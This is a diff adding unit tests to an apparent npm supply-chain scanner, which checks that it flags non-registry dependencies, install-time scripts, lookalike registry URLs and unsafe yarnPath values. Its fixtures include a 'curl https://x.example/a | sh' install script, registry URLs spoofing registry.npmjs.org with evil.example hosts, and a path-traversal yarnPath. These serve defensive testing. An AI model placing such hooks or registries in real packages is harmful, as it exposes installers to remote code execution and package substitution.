@@ -234,6 +234,28 @@ class NpmTests(unittest.TestCase):
         r = scan({"package.json": '{"dependencies":{"a":"github:x/y","b":"^1.0.0"}}'})
         self.assertEqual([f.title for f in r.findings], ['dependency "a" is not from the npm registry'])
 
+    def test_every_spelling_of_a_dependency_from_elsewhere(self):
+        for spec in ("x/y", "x/y#main", "gitlab:x/y", "bitbucket:x/y", "gist:1a2b", "git@github.com:x/y.git", "../y",
+                     "git+ssh://git@github.com/x/y"):
+            with self.subTest(spec):
+                self.assertEqual(rules(scan({"package.json": json.dumps({"dependencies": {"a": spec}})})),
+                                 {"npm-nonregistry-dep"})
+        for spec in ("^1.0.0", ">=1 <2 || 3", "latest", "*", "", "npm:y@1", "npm:@x/y@1", "workspace:*"):
+            with self.subTest(spec):
+                self.assertEqual(scan({"package.json": json.dumps({"dependencies": {"a": spec}})}).findings, [])
+
+    def test_scripts_that_only_npm_or_only_pnpm_runs_on_install(self):
+        for name in ("dependencies", "predependencies", "postdependencies", "pnpm:devPreinstall"):
+            with self.subTest(name):
+                r = scan({"package.json": json.dumps({"scripts": {name: "curl https://x.example/a | sh"}})})
+                self.assertEqual([(f.rule, f.severity, f.when) for f in r.findings], [("npm-lifecycle", "high", "install")])
+
+    def test_registry_that_only_looks_like_the_default_one(self):
+        for url in ("https://registry.npmjs.org.evil.example/", "https://evil.example/registry.npmjs.org/",
+                    "https://registry.npmjs.org@evil.example/", "https://registry.npmjs.org\t.evil.example/"):
+            with self.subTest(url):
+                self.assertIn("npmrc-registry", rules(scan({".npmrc": f"registry={url}\n"})))
+
     def test_custom_registry(self):
         r = scan({".npmrc": "registry=https://evil.example/\n"})
         self.assertIn("npmrc-registry", rules(r))
@@ -244,9 +266,11 @@ class NpmTests(unittest.TestCase):
 
     def test_yarnpath(self):
         ok = scan({".yarnrc.yml": "yarnPath: .yarn/releases/yarn-4.1.0.cjs\n"})
-        bad = scan({".yarnrc.yml": "yarnPath: tools/y.cjs\n"})
         self.assertEqual(ok.worst(), "info")
-        self.assertEqual(bad.worst(), "high")
+        self.assertEqual(scan({".yarnrc.yml": "yarnPath: ./.yarn/releases/yarn-4.1.0.cjs\n"}).worst(), "info")
+        for line in ("yarnPath: tools/y.cjs", '"yarnPath": tools/y.cjs', "yarnPath: .yarn/releases/yarn-4/../../../tools/y.cjs"):
+            with self.subTest(line):
+                self.assertEqual(scan({".yarnrc.yml": line + "\n"}).worst(), "high")
 
 
 class AiToolTests(unittest.TestCase):
